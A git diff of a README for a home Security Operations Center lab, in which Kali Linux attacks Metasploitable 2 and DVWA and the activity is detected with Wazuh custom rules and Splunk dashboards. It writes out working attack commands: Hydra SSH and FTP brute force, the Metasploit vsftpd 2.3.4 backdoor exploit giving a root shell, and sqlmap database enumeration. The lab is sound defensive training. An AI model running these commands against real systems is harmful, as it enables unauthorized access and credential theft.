@@ -1,127 +1,135 @@
-# Home SOC Lab — Attack Detection & Threat Monitoring
+<div align="center">
 
-A fully functional Security Operations Center built at home using open-source tools. This lab simulates real-world cyberattacks and demonstrates detection, alerting, and log analysis using industry-standard SIEM platforms.
+# Home SOC Lab: Attack Simulation and Detection
 
----
+**A working Security Operations Center built on a laptop: five real attacks from Kali Linux, detected by Wazuh, analysed in Splunk, and mapped to MITRE ATT&CK.**
 
-## Project Summary
+![Wazuh](https://img.shields.io/badge/SIEM-Wazuh_4.7-1565c0?style=flat-square)
+![Splunk](https://img.shields.io/badge/SIEM-Splunk_Enterprise-000000?style=flat-square&logo=splunk&logoColor=white)
+![Kali](https://img.shields.io/badge/Attacker-Kali_Linux-557C94?style=flat-square&logo=kalilinux&logoColor=white)
+![Metasploit](https://img.shields.io/badge/Exploit-Metasploit-2596CD?style=flat-square)
+![MITRE](https://img.shields.io/badge/Mapped_to-MITRE_ATT%26CK-E20000?style=flat-square)
+![VirtualBox](https://img.shields.io/badge/Lab-VirtualBox-183A61?style=flat-square&logo=virtualbox&logoColor=white)
 
-| Detail | Info |
-|--------|------|
-| Lab Type | Home SOC Lab |
-| Host Machine | Windows 11, 24GB RAM — VirtualBox |
-| SIEM Tools | Wazuh 4.7 + Splunk Enterprise |
-| Attacker Machine | Kali Linux 2019.3 |
-| Target Machine | Metasploitable 2 |
-| Attacks Simulated | 5 real-world attack techniques |
-| Status | Complete |
+</div>
 
 ---
 
-## Network Topology
+## At a glance
+
+| | |
+|---|---|
+| **Goal** | Practise the full blue-team loop: attack → log → detect → alert → investigate → document |
+| **SIEM stack** | Wazuh 4.7 (manager + agents) forwarding to Splunk Enterprise over syslog |
+| **Attacker / target** | Kali Linux → Metasploitable 2 (with DVWA) |
+| **Attacks simulated** | 5 (scan, SSH brute force, vsftpd backdoor, SQL injection, FTP brute force) |
+| **Detection content** | 4 custom Wazuh rules + a 5-panel Splunk dashboard |
+| **Volume** | 660+ Wazuh alerts from the port scan alone; 580+ events indexed in Splunk |
+
+## Network topology
 
 ```
-┌─────────────────────────────────────────────────────┐
-│           VirtualBox Host-Only Network               │
-│               192.168.56.0/24                        │
-│                                                      │
-│  ┌──────────────┐        ┌──────────────────────┐   │
-│  │  Kali Linux  │──────▶│   Metasploitable 2   │   │
-│  │192.168.56.101│        │   192.168.56.104      │   │
-│  │  (Attacker)  │        │     (Target)          │   │
-│  └──────────────┘        └──────────────────────┘   │
-│         │                          │                 │
-│         ▼                          ▼                 │
-│  ┌──────────────┐        ┌──────────────────────┐   │
-│  │ Wazuh SIEM   │◀──────│    Splunk SIEM        │   │
-│  │192.168.56.10 │        │   192.168.56.11       │   │
-│  │  (Monitor)   │──────▶│   (Log Analysis)      │   │
-│  └──────────────┘        └──────────────────────┘   │
-│                                                      │
-│  ┌──────────────────────────────────────────────┐   │
-│  │   Windows 11 Host — Wazuh Agent (Knock-Knock)│   │
-│  │                192.168.56.1                   │   │
-│  └──────────────────────────────────────────────┘   │
-└─────────────────────────────────────────────────────┘
+┌───────────────── VirtualBox host-only network 192.168.56.0/24 ─────────────────┐
+│                                                                                 │
+│   Kali Linux (attacker)            ───── attacks ─────►   Metasploitable 2      │
+│   192.168.56.101                                          192.168.56.104        │
+│                                                                  │ logs         │
+│                                                                  ▼              │
+│   Splunk Enterprise  ◄──── syslog forward ────  Wazuh Manager (Ubuntu 22.04)    │
+│   192.168.56.11                                 192.168.56.10                   │
+│                                                        ▲                        │
+│                                     Windows 11 host — Wazuh agent 192.168.56.1  │
+└─────────────────────────────────────────────────────────────────────────────────┘
 ```
 
+| VM | IP | Role |
+|---|---|---|
+| Kali Linux | 192.168.56.101 | Attacker |
+| Metasploitable 2 + DVWA | 192.168.56.104 | Vulnerable target |
+| Wazuh Manager (Ubuntu 22.04) | 192.168.56.10 | SIEM and alert engine |
+| Splunk Enterprise (Ubuntu 22.04) | 192.168.56.11 | Log analysis and dashboards |
+| Windows 11 host | 192.168.56.1 | Wazuh agent |
+
+<p align="center">
+  <img src="06-kali-vm.png" width="45%" alt="Kali Linux VM"/>
+  <img src="07-metasploitable-vm.png" width="45%" alt="Metasploitable 2 VM"/>
+</p>
+
 ---
 
-## Virtual Machines
+## Attack simulations
 
-| VM | IP Address | Role |
-|----|-----------|------|
-| Kali Linux 2019.3 | 192.168.56.101 | Attacker |
-| Metasploitable 2 | 192.168.56.104 | Vulnerable Target |
-| Wazuh Manager (Ubuntu 22.04) | 192.168.56.10 | SIEM / Alert Engine |
-| Splunk Enterprise (Ubuntu 22.04) | 192.168.56.11 | Log Analysis Platform |
-| Windows 11 Host | 192.168.56.1 | Wazuh Agent (ID: 002) |
+| # | Attack | Tool | MITRE ATT&CK | Detected by |
+|---|---|---|---|---|
+| 1 | Network port scan | Nmap `-sS` | [T1046](https://attack.mitre.org/techniques/T1046/) Network Service Discovery | Rule 100002 + 660+ alerts |
+| 2 | SSH brute force | Hydra | [T1110.001](https://attack.mitre.org/techniques/T1110/001/) Password Guessing | Rule 100001 |
+| 3 | vsftpd 2.3.4 backdoor → root shell | Metasploit | [T1190](https://attack.mitre.org/techniques/T1190/) Exploit Public-Facing Application | Rule 100004 (root login) |
+| 4 | SQL injection on DVWA | SQLMap | [T1190](https://attack.mitre.org/techniques/T1190/) Exploit Public-Facing Application | Web attack events |
+| 5 | FTP brute force | Hydra | [T1110.001](https://attack.mitre.org/techniques/T1110/001/) Password Guessing | Rule 100003 |
 
----
-
-## Attack Simulations
-
-### Attack 1 — Nmap Port Scan
-**Technique:** MITRE ATT&CK T1046 — Network Service Discovery
+<details>
+<summary><b>1. Nmap port scan</b></summary>
 
 ```bash
 nmap -sS 192.168.56.104
 ```
+Found FTP (21), SSH (22), HTTP (80) and many legacy services. Wazuh raised 660+ alerts for the scan.
 
-Generated 660+ Wazuh alerts. Identified open ports including FTP (21), SSH (22), HTTP (80), and multiple vulnerable services running on Metasploitable.
+<p align="center"><img src="01-nmap-kali.png" width="48%"/> <img src="02-nmap-wazuh.png" width="48%"/></p>
+</details>
 
----
-
-### Attack 2 — Hydra SSH Brute Force
-**Technique:** MITRE ATT&CK T1110 — Brute Force
+<details>
+<summary><b>2. Hydra SSH brute force</b></summary>
 
 ```bash
 hydra -l msfadmin -P /tmp/shortlist.txt ssh://192.168.56.104 -t 4 -V
 ```
+Credentials recovered. Wazuh logged each authentication failure with the Kali source IP, and the custom rule escalated it to a level 10 alert.
 
-Successfully cracked SSH credentials. Authentication failure alerts triggered in Wazuh with source IP tracking from Kali (192.168.56.101).
+<p align="center"><img src="03-hydra-kali.png" width="48%"/> <img src="04-hydra-success.png" width="48%"/></p>
+</details>
 
----
-
-### Attack 3 — Metasploit vsftpd Backdoor
-**Technique:** MITRE ATT&CK T1190 — Exploit Public-Facing Application
+<details>
+<summary><b>3. Metasploit vsftpd 2.3.4 backdoor</b></summary>
 
 ```bash
 use exploit/unix/ftp/vsftpd_234_backdoor
 set RHOSTS 192.168.56.104
 run
 ```
+Root shell obtained (`uid=0(root)`), which triggered the level 12 root-login rule.
 
-Obtained full root shell on target — `uid=0(root) gid=0(root)`. Demonstrated complete system compromise via known CVE in vsftpd 2.3.4.
+<p align="center"><img src="05-metasploit-shell.png" width="70%"/></p>
+</details>
 
----
-
-### Attack 4 — SQLMap SQL Injection
-**Technique:** MITRE ATT&CK T1190 — SQL Injection via DVWA
+<details>
+<summary><b>4. SQLMap SQL injection (DVWA)</b></summary>
 
 ```bash
 sqlmap -u 'http://192.168.56.104/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit' \
---cookie='security=low;PHPSESSID=<session>' --dbs --batch
+  --cookie='security=low;PHPSESSID=<session>' --dbs --batch
 ```
+Enumerated 7 databases: `dvwa`, `information_schema`, `metasploit`, `mysql`, `owasp10`, `tikiwiki`, `tikiwiki195`.
 
-Exposed 7 databases: dvwa, information_schema, metasploit, mysql, owasp10, tikiwiki, tikiwiki195.
+<p align="center"><img src="07-sqlmap-kali.png" width="70%"/></p>
+</details>
 
----
-
-### Attack 5 — FTP Brute Force
-**Technique:** MITRE ATT&CK T1110.001 — Password Guessing
+<details>
+<summary><b>5. Hydra FTP brute force</b></summary>
 
 ```bash
 hydra -l admin -P /tmp/shortlist.txt ftp://192.168.56.104 -V
 ```
+Flagged by custom rule 100003.
 
-FTP brute force attempts logged and flagged by Wazuh authentication failure rules.
+<p align="center"><img src="09-ftp-brute-wazuh.png" width="70%"/></p>
+</details>
 
 ---
 
-## SIEM Detection — Wazuh
+## Detection engineering: custom Wazuh rules
 
-### Custom Detection Rules
+`/var/ossec/etc/rules/local_rules.xml`
 
 ```xml
 <group name="local,syslog,sshd,">
@@ -149,95 +157,65 @@ FTP brute force attempts logged and flagged by Wazuh authentication failure rule
 </group>
 ```
 
-### Alert Summary
-
-| Attack | Alerts Generated |
-|--------|-----------------|
-| Nmap Port Scan | 660+ |
-| SSH Brute Force | Multiple authentication failure alerts |
-| Metasploit Shell | Root login alert (Rule 100004) |
-| SQL Injection | Web attack events logged |
-| FTP Brute Force | Authentication failure alerts |
+<p align="center"><img src="08-custom-rules.png" width="70%" alt="Custom rules in Wazuh"/></p>
 
 ---
 
-## Splunk Dashboard
+## Splunk: log analysis and dashboard
 
-Wazuh events forwarded to Splunk via syslog. 580+ events indexed under `index=wazuh`.
+Wazuh alerts are forwarded to Splunk over syslog and indexed under `index=wazuh` (580+ events).
 
-| Panel | Description |
-|-------|-------------|
-| Top 10 Security Alerts | Most frequent alert types |
-| Alert Levels Over Time | Severity trend over 24 hours |
-| Top Source IPs | Most active attacker IPs |
-| Top Rule IDs | Most triggered detection rules |
-| High Severity Alerts | Count of level 10+ alerts |
+| Panel | Purpose |
+|---|---|
+| Top 10 security alerts | Most frequent alert types |
+| Alert levels over time | Severity trend over 24 hours |
+| Top source IPs | Most active attacker addresses |
+| Top rule IDs | Which detections fire most |
+| High-severity alerts | Count of level 10+ alerts |
 
----
+Example searches:
 
-## Tools and Technologies
-
-| Category | Tools |
-|----------|-------|
-| SIEM | Wazuh 4.7, Splunk Enterprise |
-| Penetration Testing | Metasploit, Nmap, Hydra, SQLMap |
-| Vulnerable Targets | Metasploitable 2, DVWA |
-| Virtualization | VirtualBox on Windows 11 |
-| Operating Systems | Ubuntu 22.04 LTS, Kali Linux, Windows 11 |
-| Protocols Targeted | SSH, FTP, HTTP, TCP |
-
----
-
-## Repository Structure
-
-```
-home-soc-lab/
-├── README.md
-├── screenshots/
-│   ├── 01-wazuh-dashboard.png
-│   ├── 02-splunk-home.png
-│   ├── 03-wazuh-splunk-connected.png
-│   ├── 04-windows-agent-active.png
-│   ├── 05-kali-vm.png
-│   ├── 06-metasploitable-vm.png
-│   ├── 07-splunk-dashboard.png
-│   └── 08-custom-rules.png
-├── attacks/
-│   ├── 01-nmap-kali.png
-│   ├── 02-nmap-wazuh.png
-│   ├── 03-hydra-kali.png
-│   ├── 04-hydra-wazuh.png
-│   ├── 05-metasploit-shell.png
-│   ├── 06-metasploit-wazuh.png
-│   ├── 07-sqlmap-kali.png
-│   └── 08-ftp-brute.png
-└── configs/
-    └── local_rules.xml
+```spl
+index=wazuh rule.level>=10 | stats count by rule.description, data.srcip | sort -count
+index=wazuh | timechart span=1h count by rule.level
 ```
 
----
-
-## Skills Demonstrated
-
-- SIEM deployment and configuration — Wazuh and Splunk
-- Log forwarding pipeline from Wazuh to Splunk
-- Custom detection rule development for real attack patterns
-- Penetration testing using industry-standard tools
-- Alert triage and event correlation
-- Network segmentation and lab design
-- MITRE ATT&CK framework mapping
-- SOC monitoring dashboard creation in Splunk
+<p align="center">
+  <img src="screenshots02-splunk-home.png" width="48%" alt="Splunk home"/>
+  <img src="03-wazuh-splunk-connected.png" width="48%" alt="Wazuh connected to Splunk"/>
+</p>
+<p align="center">
+  <img src="09-splunk-dashboard.png" width="48%" alt="Splunk dashboard"/>
+  <img src="Image%2011%20%E2%80%94%20Splunk%20Audit%20Trail.png" width="48%" alt="Splunk audit trail"/>
+</p>
+<p align="center"><img src="05-windows-agent-active.png" width="60%" alt="Windows Wazuh agent active"/></p>
 
 ---
 
-## References
+## What I learned
 
-- [Wazuh Documentation](https://documentation.wazuh.com)
-- [Splunk Training](https://www.splunk.com/en_us/training.html)
-- [MITRE ATT&CK Framework](https://attack.mitre.org)
+- **Tuning matters.** A single Nmap scan produced 660+ alerts; without grouping and custom rules, a real analyst would drown. Rule levels and correlation are what make alerts actionable.
+- **Default rules see the event, custom rules tell the story.** Built-in SIDs fired on each failed login; the custom parent rules turned them into one clear "brute force" alert.
+- **Two SIEMs, two jobs.** Wazuh was best for host-level detection; Splunk was faster for hunting and building dashboards across the same data.
+
+## Skills demonstrated
+
+SIEM deployment (Wazuh, Splunk) · log forwarding pipelines · custom detection rules · alert triage · SPL searches and dashboards · penetration testing (Nmap, Hydra, Metasploit, SQLMap) · MITRE ATT&CK mapping · lab network design
+
+## Next steps
+
+- Add Sysmon on a Windows victim and detect credential dumping (T1003)
+- Write Sigma versions of the custom rules
+- Automate alert enrichment with [ThreatIQ](https://github.com/rajul97/ThreatIQ)
+
+## Ethical use
+
+Every attack in this repository ran inside an isolated host-only network against intentionally vulnerable machines that I own.
 
 ---
 
-## Connect
+<div align="center">
 
-[LinkedIn](https://linkedin.com/in/rajul-gupta-5b87a0188/) | [GitHub](https://github.com/rajul97)
+**[Rajul Gupta](https://github.com/rajul97)** · SOC Analyst · London · [LinkedIn](https://linkedin.com/in/rajul-gupta-5b87a0188/)
+
+</div>
